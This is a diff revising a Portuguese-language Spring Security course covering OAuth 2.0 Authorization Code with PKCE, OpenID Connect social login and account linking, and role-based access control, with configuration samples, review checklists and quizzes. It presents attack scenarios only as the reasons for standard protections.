+- Sim, é o padrão de login da web
+- Sim, desde que use PKCE
+- Apenas com Client Credentials
+> Usar OAuth puro como login é o erro conceitual mais comum na área.
+
+P: Qual fluxo usar para um serviço que chama outro, sem usuário envolvido?
+- Authorization Code
++ Client Credentials
+- Implicit
+- Password
+> O token representa o próprio serviço, e as permissões vêm dos scopes concedidos ao cliente.
+
+P: Por que o fluxo Implicit foi abandonado?
++ Porque devolve o token diretamente na URL, onde ele fica em histórico, logs e referrers
+- Porque é lento
+- Porque não suporta refresh token
+- Porque exige client secret
+> Authorization Code + PKCE oferece a mesma conveniência sem expor o token.
+
+P: O que `issuer-uri` configura automaticamente em um Resource Server?
++ Descoberta dos endpoints, busca das chaves públicas no JWKS e validação de assinatura, `iss` e `exp`
+- Apenas o endereço do servidor de autorização
+- O client secret
+- Os papéis do usuário
+> É o caminho mais curto entre "tenho um provedor" e "minha API valida tokens dele".
+```
+
+---
+
+## 9. Authorization Code + PKCE, passo a passo
+
+Este é o fluxo que você vai usar sempre que houver um usuário. Vale entender cada parâmetro: é o que permite revisar uma integração e achar o erro.
+
+### O fluxo completo
+
+```text title="os nove passos"
+ Usuário/Navegador        Client (seu app)         Auth Server          Resource Server (API)
+        │                        │                       │                       │
+        │ 1. clica "Entrar"      │                       │                       │
+        │───────────────────────►│                       │                       │
+        │                        │ 2. gera code_verifier (aleatório)             │
+        │                        │    code_challenge = SHA256(code_verifier)     │
+        │ 3. redireciona ──────────────────────────────► │                       │
+        │    /authorize?response_type=code&client_id=…&redirect_uri=…            │
+        │               &scope=…&state=XYZ&code_challenge=…&code_challenge_method=S256
+        │ 4. usuário faz login e consente no servidor de autorização             │
+        │ ◄──── 5. redireciona para redirect_uri?code=ABC&state=XYZ              │
+        │───────────────────────►│                       │                       │
+        │                        │ 6. confere o state    │                       │
+        │                        │ 7. POST /token (code, code_verifier, client_id)
+        │                        │──────────────────────►│                       │
+        │                        │ ◄── 8. access_token (+ refresh, + id_token)   │
+        │                        │ 9. GET /api/recurso  Authorization: Bearer …  │
+        │                        │──────────────────────────────────────────────►│
+```
+
+### Por que cada parâmetro existe
+
+| Parâmetro | Protege contra |
+| --- | --- |
+| `code` em vez de token | Token nunca passa pela barra de endereço |
+| `state` | CSRF no fluxo de login: a resposta é amarrada ao pedido |
+| `code_challenge` / `code_verifier` (PKCE) | Interceptação do `code` por outro aplicativo |
+| `redirect_uri` exata | Desvio do `code` para um site do atacante |
+| `scope` | Excesso de permissão |
+
+### PKCE na mão
+
+```java title="src/main/java/br/com/loja/exemplo/Pkce.java"
 // 1) no início do fluxo, o cliente gera:
 byte[] bytes = new byte[32];
 new SecureRandom().nextBytes(bytes);
 String codeVerifier = Base64.getUrlEncoder().withoutPadding().encodeToString(bytes);
 
+// 2) e deriva o desafio:
 String codeChallenge = Base64.getUrlEncoder().withoutPadding().encodeToString(
-    MessageDigest.getInstance("SHA-256").digest(codeVerifier.getBytes(StandardCharsets.US_ASCII)));
+    MessageDigest.getInstance("SHA-256")
+        .digest(codeVerifier.getBytes(StandardCharsets.US_ASCII)));
 ```
 
-```text
-# 2) redirecionamento ao servidor de autorização
+```text title="requisição de autorização"
 GET /authorize
   ?response_type=code
   &client_id=loja-web
-  &redirect_uri=https://app.loja.com/callback      ← cadastrada, exata, sem curinga
+  &redirect_uri=https://app.loja.com/callback     ← cadastrada, exata, sem curinga
   &scope=openid%20profile%20email
-  &state=aG9qZS1lLXVtLWRpYS1ib20                   ← aleatório, conferido na volta
+  &state=aG9qZS1lLXVtLWRpYS1ib20                  ← aleatório, conferido na volta
   &code_challenge=E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM
   &code_challenge_method=S256
 ```
 
-```bash
-# 3) troca do código pelo token (o code_verifier prova que é o mesmo cliente)
+```bash title="terminal — troca do código pelo token"
 curl -X POST https://auth.loja.com/token \
   -d grant_type=authorization_code \
   -d code=$CODE \
@@ -1869,62 +1921,35 @@ curl -X POST https://auth.loja.com/token \
   -d code_verifier=$CODE_VERIFIER
 ```
 
-#### Resource Server com scopes
+:::bastidor O que o PKCE impede
+Em um celular, um aplicativo malicioso pode registrar o mesmo esquema de URL e interceptar o `code` na volta. Sem PKCE, ele trocaria o código por um token. Com PKCE, a troca exige o `code_verifier`, que nunca saiu do aplicativo legítimo.
+:::
 
-```yaml
-spring:
-  security:
-    oauth2:
-      resourceserver:
-        jwt:
-          issuer-uri: http://localhost:8081/realms/loja
-```
+### No Spring, como cliente
 
-```java
-http.authorizeHttpRequests(a -> a
-    .requestMatchers(HttpMethod.GET,    "/api/pedidos/**").hasAuthority("SCOPE_pedidos:ler")
-    .requestMatchers(HttpMethod.POST,   "/api/pedidos/**").hasAuthority("SCOPE_pedidos:escrever")
-    .requestMatchers(HttpMethod.DELETE, "/api/pedidos/**").hasAuthority("SCOPE_pedidos:admin")
-    .anyRequest().authenticated())
-  .oauth2ResourceServer(o -> o.jwt(Customizer.withDefaults()));
-```
-
-```java
-// convertendo as roles do Keycloak (realm_access.roles) em authorities
-@Bean
-JwtAuthenticationConverter keycloakConverter() {
-    var conversor = new JwtAuthenticationConverter();
-    conversor.setJwtGrantedAuthoritiesConverter(jwt -> {
-        var escopos = new JwtGrantedAuthoritiesConverter().convert(jwt);           // SCOPE_*
-        Map<String, Object> realm = jwt.getClaim("realm_access");
-        List<String> roles = realm == null ? List.of() : (List<String>) realm.getOrDefault("roles", List.of());
-        var todas = new ArrayList<GrantedAuthority>(escopos);
-        roles.forEach(r -> todas.add(new SimpleGrantedAuthority("ROLE_" + r.toUpperCase())));
-        return todas;
-    });
-    return conversor;
-}
-```
-
-#### Login social como *client*
-
-```yaml
+```yaml title="src/main/resources/application.yml"
 spring:
   security:
     oauth2:
       client:
         registration:
-          github:
-            client-id: ${GITHUB_CLIENT_ID}
-            client-secret: ${GITHUB_CLIENT_SECRET}
-            scope: read:user, user:email
+          keycloak:
+            client-id: loja-web
+            client-secret: ${KC_SECRET}
+            scope: openid, profile, email
+            authorization-grant-type: authorization_code
             redirect-uri: "{baseUrl}/login/oauth2/code/{registrationId}"
+        provider:
+          keycloak:
+            issuer-uri: http://localhost:8081/realms/loja
 ```
 
-```java
+```java title="src/main/java/br/com/loja/config/OAuthClientConfig.java"
 @Bean
 SecurityFilterChain web(HttpSecurity http) throws Exception {
-    http.authorizeHttpRequests(a -> a.requestMatchers("/", "/erro").permitAll().anyRequest().authenticated())
+    http.authorizeHttpRequests(a -> a
+            .requestMatchers("/", "/login", "/erro").permitAll()
+            .anyRequest().authenticated())
         .oauth2Login(o -> o
             .loginPage("/login")
             .defaultSuccessUrl("/painel", true)
@@ -1933,18 +1958,15 @@ SecurityFilterChain web(HttpSecurity http) throws Exception {
 }
 ```
 
-```java
-@GetMapping("/api/eu")
-Map<String, Object> eu(@AuthenticationPrincipal OAuth2User user) {
-    return Map.of("login", user.getAttribute("login"), "nome", user.getAttribute("name"));
-}
-```
+O Spring gera `/oauth2/authorization/keycloak`, cria e confere o `state`, aplica PKCE quando o cliente é público, trata o *callback* e troca o código. Você não escreve nada disso.
 
-#### Chamando outra API em nome do usuário
+### Chamando outra API em nome do usuário
 
-```java
+```java title="src/main/java/br/com/loja/integracao/ReposController.java"
 @GetMapping("/api/meus-repos")
-List<Map<String, Object>> repos(@RegisteredOAuth2AuthorizedClient("github") OAuth2AuthorizedClient cliente) {
+List<Map<String, Object>> repos(
+        @RegisteredOAuth2AuthorizedClient("github") OAuth2AuthorizedClient cliente) {
+
     return RestClient.create()
         .get().uri("https://api.github.com/user/repos")
         .header(HttpHeaders.AUTHORIZATION, "Bearer " + cliente.getAccessToken().getTokenValue())
@@ -1953,215 +1975,106 @@ List<Map<String, Object>> repos(@RegisteredOAuth2AuthorizedClient("github") OAut
 }
 ```
 
-#### Checklist de revisão de um fluxo OAuth 2.0
+### Revisão de uma integração
 
-```text
+```text title="checklist"
 [ ] Fluxo é Authorization Code + PKCE (nunca Implicit nem Password)
 [ ] redirect_uri cadastrada, exata, https, sem curinga
 [ ] state gerado por requisição e conferido na volta
-[ ] client_secret só em cliente confidencial (servidor), nunca em SPA/mobile
-[ ] scopes mínimos e específicos por operação
+[ ] client_secret só em cliente confidencial (servidor), nunca em SPA ou mobile
+[ ] scopes mínimos e específicos
 [ ] a API valida iss, aud, exp e o scope exigido
 [ ] access token curto; refresh com rotação
 [ ] token nunca aparece em URL, log ou mensagem de erro
 ```
 
----
+:::erro `redirect_uri` com curinga
+`https://app.loja.com/*` parece conveniente e é uma porta aberta: qualquer caminho da aplicação — inclusive um com redirecionamento aberto — pode virar destino do `code`.
+:::
 
-### Erros comuns
+:::mapa Mapa mental
+O `code` passa pelo navegador; o **token** só pelo canal de trás.
+`state` protege contra CSRF; **PKCE** protege o `code` contra interceptação.
+`redirect_uri` exata, sem curinga, é parte da segurança.
+No Spring, `oauth2Login` implementa o fluxo inteiro — o seu trabalho é a configuração e a revisão.
+:::
 
-- Tratar OAuth 2.0 como mecanismo de **login** (use OIDC).
-- Aceitar um token válido, mas emitido **para outra API** (`aud` não conferido).
-- *Redirect URI* com curinga (permite roubo do `code`).
-- Colocar `client_secret` em app mobile/SPA (público não guarda segredo).
-- Ignorar `state` (abre brecha a CSRF de login).
+```quiz
+P: Para que serve o parâmetro `state`?
++ Para amarrar a resposta ao pedido original, prevenindo CSRF no fluxo de login
+- Para guardar a página de destino depois do login
+- Para identificar o usuário
+- Para assinar o código de autorização
+> Ele pode até carregar o destino, mas a função de segurança é a verificação na volta.
 
-### Exercícios
+P: O que o PKCE impede, que o `state` sozinho não impede?
++ Que outro aplicativo que intercepte o `code` consiga trocá-lo por um token
+- Ataques de força bruta na senha
+- Que o token expire cedo demais
+- Que o usuário veja o token
+> O `code_verifier` nunca sai do cliente legítimo, então o `code` sozinho não tem valor.
 
-1. Desenhe de memória o fluxo Authorization Code + PKCE e explique para que serve cada parâmetro.
-2. Suba um **Keycloak** com Docker, crie um *realm*, um cliente e um usuário e obtenha um token.
-3. Configure sua API como *Resource Server* apontando para o Keycloak e exija um *scope*.
-4. Implemente login com GitHub usando `oauth2Login` e imprima os dados do usuário em `/api/eu`.
+P: Por que `client_secret` não deve existir em uma SPA?
++ Porque todo o código de uma SPA é público, então o segredo deixaria de ser segredo
+- Porque SPAs não suportam OAuth
+- Porque o navegador bloqueia o cabeçalho
+- Porque o secret expira rápido demais
+> É exatamente o problema que o PKCE resolve para clientes públicos.
 
-```yaml
-# docker-compose para estudo (Keycloak)
-services:
-  keycloak:
-    image: quay.io/keycloak/keycloak:latest
-    command: start-dev
-    environment:
-      KC_BOOTSTRAP_ADMIN_USERNAME: admin
-      KC_BOOTSTRAP_ADMIN_PASSWORD: admin
-    ports: ["8081:8080"]
+P: Qual é o risco de aceitar `redirect_uri` com curinga?
++ O `code` pode ser desviado para um caminho controlado pelo atacante dentro do domínio
+- Aumenta a latência do login
+- Impede o uso de HTTPS
+- Invalida o `state`
+> Combinado com um redirecionamento aberto na aplicação, o código vaza para fora do domínio.
 ```
 
 ---
 
-## 6. OpenID Connect (OIDC)
+## 10. OpenID Connect e login social
 
-**OpenID Connect** é uma **camada de identidade sobre o OAuth 2.0**. Se o OAuth responde "este app pode acessar X?", o OIDC acrescenta "**quem** é o usuário que acabou de entrar?".
+OIDC é uma camada de identidade sobre o OAuth 2.0. Se o OAuth responde "este app pode acessar X?", o OIDC acrescenta "**quem** é o usuário que acabou de entrar?".
 
-### O que o OIDC adiciona
+### O que o OIDC acrescenta
 
 | Elemento | Descrição |
 | --- | --- |
-| **ID Token** | Um **JWT** que descreve a **autenticação** do usuário (`sub`, `name`, `email`, `iat`, `exp`, `nonce`…) |
-| Scope `openid` | Obrigatório: é ele que "liga" o OIDC (`openid profile email`) |
-| **UserInfo endpoint** | Devolve mais dados do usuário (nome, e-mail, foto) |
-| **Discovery** | `/.well-known/openid-configuration` lista todos os endpoints e chaves |
-| **JWKS** | Endpoint com as chaves públicas para validar assinaturas |
+| **ID Token** | Um JWT que descreve a **autenticação** (`sub`, `name`, `email`, `nonce`…) |
+| Scope `openid` | Obrigatório: é ele que liga o OIDC |
+| **UserInfo** | Endpoint com mais dados do usuário |
+| **Discovery** | `/.well-known/openid-configuration` lista endpoints e chaves |
+| **JWKS** | Chaves públicas para validar assinaturas |
 
 ### ID token ≠ access token
 
 | | ID Token | Access Token |
 | --- | --- | --- |
-| Para quem | O **client** (seu app) | A **API** (resource server) |
+| Para quem | O **client** (seu app) | A **API** |
 | Serve para | Saber **quem** logou | **Acessar** recursos |
-| Enviar à API? | **Não** | **Sim** (`Authorization: Bearer`) |
+| Enviar à API? | **Não** | **Sim** |
 | Formato | Sempre JWT | JWT ou opaco |
 
-Erro clássico: mandar o ID token para a API como se fosse credencial de acesso.
+:::erro Mandar o ID token para a API
+É o erro mais comum em integrações OIDC. O ID token é destinado ao cliente, tem audiência diferente e não representa autorização de acesso.
+:::
 
-### Claims padrão
-
-```json
+```json title="um ID token típico"
 {
   "iss": "https://accounts.google.com",
   "sub": "110169484474386276334",
   "aud": "meu-client-id",
-  "exp": 1797993600, "iat": 1797990000,
+  "exp": 1797993600,
+  "iat": 1797990000,
   "nonce": "n-0S6_WzA2Mj",
   "email": "ana@exemplo.com",
   "email_verified": true,
-  "name": "Ana Souza",
-  "picture": "https://…"
+  "name": "Ana Souza"
 }
 ```
 
-O **`sub`** é o identificador **estável** do usuário naquele provedor. **Não use o e-mail como chave de identidade** (pode mudar). Use o par (`iss`, `sub`).
+### Configuração com vários provedores
 
-### `nonce` e `state`
-
-- `state`: liga a resposta ao pedido e previne CSRF no redirecionamento.
-- `nonce`: vai dentro do ID token e **previne repetição** (*replay*) de um token interceptado.
-
-O Spring gera e confere ambos para você.
-
-### Login com OIDC no Spring
-
-Com provedores conhecidos (Google, por exemplo), basta o *client id/secret*; o Spring descobre o resto:
-
-```yaml
-spring:
-  security:
-    oauth2:
-      client:
-        registration:
-          google:
-            client-id: ${GOOGLE_CLIENT_ID}
-            client-secret: ${GOOGLE_CLIENT_SECRET}
-            scope: openid, profile, email
-```
-
-```java
-@GetMapping("/api/eu")
-Map<String, Object> eu(@AuthenticationPrincipal OidcUser user) {
-    return Map.of(
-        "sub", user.getSubject(),
-        "email", user.getEmail(),
-        "nome", user.getFullName(),
-        "emailVerificado", user.getEmailVerified());
-}
-```
-
-Para um provedor genérico (Keycloak), use `issuer-uri` e o Spring busca a configuração:
-
-```yaml
-spring.security.oauth2.client:
-  registration:
-    keycloak:
-      client-id: meu-app
-      client-secret: ${KC_SECRET}
-      scope: openid, profile, email
-      authorization-grant-type: authorization_code
-  provider:
-    keycloak:
-      issuer-uri: https://auth.minhaempresa.com/realms/principal
-```
-
-### Vinculando o usuário externo ao seu banco
-
-O login social prova quem é a pessoa, mas **seus dados e papéis** continuam no **seu** banco. Padrão comum:
-
-```java
-@Service
-class UsuarioOidcService extends OidcUserService {
-
-    private final UsuarioRepository repo;
-    UsuarioOidcService(UsuarioRepository repo) { this.repo = repo; }
-
-    @Override
-    public OidcUser loadUser(OidcUserRequest req) {
-        OidcUser oidc = super.loadUser(req);
-        // encontra por (provedor, sub); cria no primeiro acesso com papel USER
-        Usuario u = repo.findByProvedorAndSub(req.getClientRegistration().getRegistrationId(), oidc.getSubject())
-            .orElseGet(() -> repo.save(Usuario.externo(oidc.getEmail(), oidc.getSubject())));
-        // devolve authorities do SEU banco
-        return new DefaultOidcUser(authoritiesDe(u), oidc.getIdToken(), oidc.getUserInfo());
-    }
-}
-```
-
-**Cuidado com a vinculação por e-mail:** só vincule contas por e-mail se `email_verified` for `true` e o provedor for confiável; caso contrário, um atacante cria uma conta no provedor com o seu e-mail e assume sua conta.
-
-### Logout
-
-OIDC define **logout iniciado pelo RP** (*RP-Initiated Logout*): além de encerrar a sessão local, redireciona ao provedor para encerrar a sessão de lá (`end_session_endpoint`).
-
-```java
-http.logout(l -> l.logoutSuccessHandler(oidcLogoutHandler(clientRegistrationRepository)));
-```
-
-### SSO
-
-O **Single Sign-On** é a consequência natural: o usuário autentica **uma vez** no provedor de identidade e acessa várias aplicações sem novo login. Por isso Keycloak, Entra ID, Okta e similares existem.
-
-### Quando usar cada coisa
-
-| Necessidade | Escolha |
-| --- | --- |
-| API própria, usuários próprios, um só sistema | Login local + JWT próprio (tópicos 2 a 4) |
-| "Entrar com Google/GitHub" | OIDC (OAuth2 Client) |
-| Várias aplicações compartilhando login | OIDC com provedor central (Keycloak, Entra, Okta) |
-| Serviço chamando serviço | OAuth2 *Client Credentials* |
-| API recebendo tokens de um provedor | *Resource Server* (JWT/JWKS) |
-
-### Mais exemplos na prática
-
-#### Lendo a configuração de descoberta
-
-```bash
-curl -s https://accounts.google.com/.well-known/openid-configuration | jq '{
-  issuer, authorization_endpoint, token_endpoint, userinfo_endpoint, jwks_uri,
-  scopes_supported, id_token_signing_alg_values_supported }'
-```
-
-```json
-{
-  "issuer": "https://accounts.google.com",
-  "authorization_endpoint": "https://accounts.google.com/o/oauth2/v2/auth",
-  "token_endpoint": "https://oauth2.googleapis.com/token",
-  "userinfo_endpoint": "https://openidconnect.googleapis.com/v1/userinfo",
-  "jwks_uri": "https://www.googleapis.com/oauth2/v3/certs",
-  "scopes_supported": ["openid", "email", "profile"]
-}
-```
-
-É esse documento que permite ao Spring configurar tudo a partir de uma única propriedade `issuer-uri`.
-
-#### Vários provedores ao mesmo tempo
-
-```yaml
+```yaml title="src/main/resources/application.yml"
 spring:
   security:
     oauth2:
@@ -2179,37 +2092,33 @@ spring:
             client-id: loja-web
             client-secret: ${KC_SECRET}
             scope: openid, profile, email
-            authorization-grant-type: authorization_code
         provider:
           keycloak:
             issuer-uri: http://localhost:8081/realms/loja
 ```
 
-```html
-<!-- links gerados pelo Spring -->
+```html title="src/main/resources/templates/login.html"
 <a href="/oauth2/authorization/google">Entrar com Google</a>
 <a href="/oauth2/authorization/github">Entrar com GitHub</a>
 <a href="/oauth2/authorization/keycloak">Entrar com a conta corporativa</a>
 ```
 
-#### Vinculando a conta externa ao usuário local
+### Vinculando a conta externa à local
 
-```java
-@Entity
-@Table(name = "identidade_externa",
-       uniqueConstraints = @UniqueConstraint(columnNames = {"provedor", "sub"}))
-class IdentidadeExterna {
-    @Id @GeneratedValue Long id;
-    @ManyToOne(fetch = FetchType.LAZY) Usuario usuario;
-    String provedor;          // "google", "github", "keycloak"
-    String sub;               // identificador estável NAQUELE provedor
-    Instant vinculadoEm;
-}
+```sql title="src/main/resources/db/migration/V22__identidade_externa.sql"
+create table identidade_externa (
+  id          bigint       generated always as identity primary key,
+  usuario_id  bigint       not null references usuario(id) on delete cascade,
+  provedor    varchar(40)  not null,
+  sub         varchar(255) not null,
+  vinculado_em timestamptz not null default now(),
+  constraint uk_identidade unique (provedor, sub)       -- a chave real é o PAR
+);
 ```
 
-```java
+```java title="src/main/java/br/com/loja/auth/OidcVinculoService.java"
 @Service
-class OidcVinculoService extends OidcUserService {
+public class OidcVinculoService extends OidcUserService {
 
     private final UsuarioRepository usuarios;
     private final IdentidadeExternaRepository identidades;
@@ -2231,11 +2140,12 @@ class OidcVinculoService extends OidcUserService {
     }
 
     private Usuario vincularOuCriar(String provedor, String sub, OidcUser oidc) {
-        String email = oidc.getEmail();
         boolean verificado = Boolean.TRUE.equals(oidc.getEmailVerified());
 
-        Usuario usuario = (verificado ? usuarios.findByEmailIgnoreCase(email) : Optional.<Usuario>empty())
-            .orElseGet(() -> usuarios.save(Usuario.externo(email, oidc.getFullName())));
+        Usuario usuario = (verificado                                   // ① o ponto crítico
+                ? usuarios.findByEmailIgnoreCase(oidc.getEmail())
+                : Optional.<Usuario>empty())
+            .orElseGet(() -> usuarios.save(Usuario.externo(oidc.getEmail(), oidc.getFullName())));
 
         identidades.save(new IdentidadeExterna(usuario, provedor, sub));
         return usuario;
@@ -2243,22 +2153,29 @@ class OidcVinculoService extends OidcUserService {
 }
 ```
 
-> A linha `verificado ? … : Optional.empty()` é o ponto de segurança: **sem `email_verified`, nunca vincule a uma conta existente**. Caso contrário, qualquer pessoa cria uma conta no provedor com o e-mail da vítima e assume a conta local.
+:::erro Vincular por e-mail não verificado
+Se o provedor não confirmou o e-mail, qualquer pessoa pode criar uma conta lá com o e-mail da vítima e, ao entrar pelo login social, assumir a conta local. **Só vincule quando `email_verified` for verdadeiro.**
+:::
 
-#### Trocando o login social por um JWT próprio
+:::dica Identifique pelo par (`iss`, `sub`)
+O e-mail muda; o `sub` é estável dentro do provedor. Dois provedores podem usar o mesmo `sub`, por isso a chave é o par.
+:::
 
-Padrão comum em SPA: o usuário entra pelo Google, e a sua API devolve **o seu** token.
+### Trocando o login social pelo seu próprio token
 
-```java
+Padrão comum em SPA: o usuário entra pelo Google e a sua API devolve **o seu** JWT.
+
+```java title="src/main/java/br/com/loja/auth/SucessoOidcHandler.java"
 @Component
-class SucessoOidcHandler implements AuthenticationSuccessHandler {
+public class SucessoOidcHandler implements AuthenticationSuccessHandler {
 
     private final TokenService tokens;
+    private final UsuarioDetailsService usuarios;
 
     @Override
     public void onAuthenticationSuccess(HttpServletRequest req, HttpServletResponse res,
                                         Authentication auth) throws IOException {
-        var usuario = carregarLocal(auth);
+        var usuario = usuarios.carregarPorOidc(auth);
         var par = tokens.emitirPar(usuario, null);
 
         ResponseCookie refresh = ResponseCookie.from("refresh", par.refreshToken())
@@ -2270,228 +2187,104 @@ class SucessoOidcHandler implements AuthenticationSuccessHandler {
 }
 ```
 
-```java
-http.oauth2Login(o -> o.successHandler(sucessoOidcHandler));
-```
+### Logout que encerra os dois lados
 
-#### Logout que também encerra a sessão no provedor
-
-```java
+```java title="src/main/java/br/com/loja/config/LogoutConfig.java"
 @Bean
 LogoutSuccessHandler oidcLogout(ClientRegistrationRepository registros) {
     var handler = new OidcClientInitiatedLogoutSuccessHandler(registros);
     handler.setPostLogoutRedirectUri("{baseUrl}/");
     return handler;
 }
-
-@Bean
-SecurityFilterChain web(HttpSecurity http, LogoutSuccessHandler oidcLogout) throws Exception {
-    http.logout(l -> l.logoutSuccessHandler(oidcLogout));
-    return http.build();
-}
 ```
 
-#### Lendo e validando um ID token manualmente
-
-```java
-@Service
-class IdTokenService {
-
-    Jwt validar(String idToken, String issuer, String clientId, String nonceEsperado) {
-        JwtDecoder decoder = JwtDecoders.fromIssuerLocation(issuer);     // busca o JWKS
-        Jwt jwt = decoder.decode(idToken);
-
-        if (!jwt.getAudience().contains(clientId)) throw new BadCredentialsException("aud inválido");
-        if (!issuer.equals(jwt.getIssuer().toString())) throw new BadCredentialsException("iss inválido");
-        if (!Objects.equals(nonceEsperado, jwt.getClaimAsString("nonce")))
-            throw new BadCredentialsException("nonce inválido (possível replay)");
-        return jwt;
-    }
-}
-```
-
-#### Mapa de decisão
+### Mapa de decisão
 
 ```text
-Tenho usuários próprios, um sistema só
-   → login local + JWT próprio (tópicos 2 a 4)
+Usuários próprios, um sistema só          → login local + JWT próprio (aulas 2 a 7)
+"Entrar com Google/GitHub"                 → OIDC como OAuth2 Client (esta aula)
+Várias aplicações, um login só             → provedor central (Keycloak, Entra, Okta)
+Serviço chamando serviço                   → Client Credentials (aula 8)
+API recebendo tokens de um provedor        → Resource Server com issuer-uri (aula 6)
+```
 
-Quero "Entrar com Google/GitHub"
-   → OIDC como OAuth2 Client (este tópico)
+:::mapa Mapa mental
+OIDC = OAuth 2.0 + identidade, com `openid` no scope e um **ID token** para o cliente.
+ID token descreve o login; access token acessa recursos — e nunca se trocam de lugar.
+Identidade externa se guarda por (`provedor`, `sub`), não por e-mail.
+Vincular contas exige `email_verified`.
+:::
 
-Tenho 5 aplicações internas e quero um login só
-   → provedor central (Keycloak/Entra/Okta) + cada app como Client ou Resource Server
+```quiz
+P: Qual é a diferença essencial entre ID token e access token?
++ O ID token descreve a autenticação e é destinado ao cliente; o access token autoriza chamadas à API
+- O ID token é opaco e o access token é JWT
+- O ID token dura mais
+- Não há diferença prática
+> Enviar o ID token à API é um erro clássico: ele tem outra audiência e outro propósito.
 
-Serviço A chama o serviço B, sem usuário
-   → OAuth2 Client Credentials (tópico 5)
+P: Por que identificar o usuário externo pelo par (`provedor`, `sub`) e não pelo e-mail?
++ Porque o e-mail pode mudar, enquanto o `sub` é estável dentro do provedor
+- Porque o e-mail não vem no ID token
+- Porque o `sub` é criptografado
+- Porque o e-mail é maior
+> E porque dois provedores diferentes podem, em tese, emitir o mesmo `sub`.
 
-Minha API recebe tokens de um provedor
-   → Resource Server com issuer-uri (JWKS)
+P: Qual é o risco de vincular automaticamente a conta local quando `email_verified` é falso?
++ Um atacante cria conta no provedor com o e-mail da vítima e assume a conta local
+- O usuário recebe dois e-mails de boas-vindas
+- O login fica mais lento
+- O token expira cedo
+> É uma tomada de conta completa, sem precisar da senha da vítima.
+
+P: Para que serve o `nonce` no OIDC?
++ Para impedir a reutilização (*replay*) de um ID token interceptado
+- Para identificar o cliente
+- Para assinar o token
+- Para renovar o access token
+> O cliente gera o `nonce`, ele volta dentro do ID token, e o cliente confere se é o mesmo.
 ```
 
 ---
 
-### Erros comuns
+## 11. RBAC: papéis e permissões
 
-- Usar o ID token para chamar APIs.
-- Identificar o usuário pelo e-mail em vez de (`iss`, `sub`).
-- Vincular contas por e-mail **não verificado**.
-- Não validar `iss`/`aud`/`nonce` (o Spring valida, mas implementações manuais esquecem).
-- Reinventar login social sem biblioteca madura.
+Com a identidade resolvida, vem a pergunta seguinte: o que cada pessoa pode fazer? RBAC organiza isso em papéis, em vez de permissões soltas por usuário.
 
-### Exercícios
-
-1. Abra `/.well-known/openid-configuration` do Google (ou do seu Keycloak) e identifique `authorization_endpoint`, `token_endpoint` e `jwks_uri`.
-2. Configure login com Google ou GitHub e imprima o `OidcUser` em um endpoint.
-3. Persista o usuário no primeiro login pela chave (`provedor`, `sub`), com papel `USER`.
-4. Explique, com suas palavras, por que o ID token não deve ir no cabeçalho `Authorization` da sua API.
-
----
-
-## 7. RBAC: controle de acesso por papéis
-
-**RBAC** (*Role-Based Access Control*) organiza permissões em **papéis**: em vez de dar permissões usuário por usuário, você atribui **papéis** e cada papel carrega suas permissões.
-
-### Conceitos
-
-```text
+```text title="o modelo"
 Usuário ──(tem)──► Papel ──(concede)──► Permissão
-  Ana             GERENTE               pedido:ler, pedido:cancelar, relatorio:ver
-  Bruno           ATENDENTE             pedido:ler, pedido:criar
+  Ana               GERENTE             pedido:ler, pedido:cancelar, relatorio:ver
+  Bruno             ATENDENTE           pedido:ler, pedido:criar
 ```
 
-| Termo | Exemplo |
+### A pegadinha do `ROLE_`
+
+| Você escreve | O Spring procura |
 | --- | --- |
-| **Papel** (*role*) | `ADMIN`, `GERENTE`, `USER` |
-| **Permissão** (*authority*/*privilege*) | `pedido:cancelar`, `usuario:excluir` |
-| **Atribuição** | Quais papéis o usuário tem |
-
-Benefícios: administração simples (muda o papel, muda para todos), auditoria clara e o **princípio do menor privilégio**.
-
-### `ROLE_` vs authority: a pegadinha
-
-No Spring, **papéis são authorities com o prefixo `ROLE_`**:
-
-| Você escreve | O Spring procura a authority |
-| --- | --- |
-| `hasRole("ADMIN")` | `ROLE_ADMIN` |
-| `hasAuthority("ROLE_ADMIN")` | `ROLE_ADMIN` |
-| `hasAuthority("pedido:cancelar")` | `pedido:cancelar` |
+| `hasRole("ADMIN")` | authority `ROLE_ADMIN` |
+| `hasAuthority("ROLE_ADMIN")` | authority `ROLE_ADMIN` |
+| `hasAuthority("pedido:cancelar")` | authority `pedido:cancelar` |
 | `hasAnyRole("ADMIN","GERENTE")` | `ROLE_ADMIN` **ou** `ROLE_GERENTE` |
 
-Convenção prática: **papéis** (`ROLE_*`) para perfis grosseiros e **authorities finas** (`recurso:ação`) para permissões específicas.
+:::erro `hasRole("ROLE_ADMIN")`
+O Spring acrescenta o prefixo sozinho, então isso procura `ROLE_ROLE_ADMIN` e nega acesso a todo mundo — sem nenhum erro no log que explique.
+:::
 
-### Modelagem no banco
+Convenção prática: **papéis** (`ROLE_*`) para perfis grosseiros, **authorities finas** (`recurso:ação`) para permissões específicas.
 
-```sql
-create table papel (
-  id bigint generated always as identity primary key,
-  nome varchar(40) not null unique            -- 'ADMIN', 'USER'
-);
+### O modelo no banco
 
+```sql title="src/main/resources/db/migration/V23__permissoes.sql"
 create table permissao (
-  id bigint generated always as identity primary key,
-  nome varchar(60) not null unique            -- 'pedido:cancelar'
+  id   bigint      generated always as identity primary key,
+  nome varchar(60) not null unique                  -- recurso:acao
 );
 
 create table papel_permissao (
-  papel_id bigint not null references papel(id),
-  permissao_id bigint not null references permissao(id),
-  primary key (papel_id, permissao_id)
-);
-
-create table usuario_papel (
-  usuario_id bigint not null references usuario(id),
-  papel_id bigint not null references papel(id),
-  primary key (usuario_id, papel_id)
-);
-```
-
-Carregando papéis **e** permissões como authorities:
-
-```java
-List<GrantedAuthority> authoritiesDe(Usuario u) {
-    var lista = new ArrayList<GrantedAuthority>();
-    for (Papel p : u.getPapeis()) {
-        lista.add(new SimpleGrantedAuthority("ROLE_" + p.getNome()));
-        for (Permissao perm : p.getPermissoes()) {
-            lista.add(new SimpleGrantedAuthority(perm.getNome()));
-        }
-    }
-    return lista;
-}
-```
-
-### Hierarquia de papéis
-
-Se `ADMIN` deve poder tudo que `GERENTE` pode, que por sua vez pode tudo que `USER` pode:
-
-```java
-@Bean
-RoleHierarchy roleHierarchy() {
-    return RoleHierarchyImpl.fromHierarchy("""
-        ROLE_ADMIN > ROLE_GERENTE
-        ROLE_GERENTE > ROLE_USER
-        """);
-}
-```
-
-Para valer na segurança de métodos, exponha também um `MethodSecurityExpressionHandler` que use essa hierarquia (confira a documentação da sua versão: o suporte a `RoleHierarchy` em `authorizeHttpRequests` e em métodos tem detalhes de configuração).
-
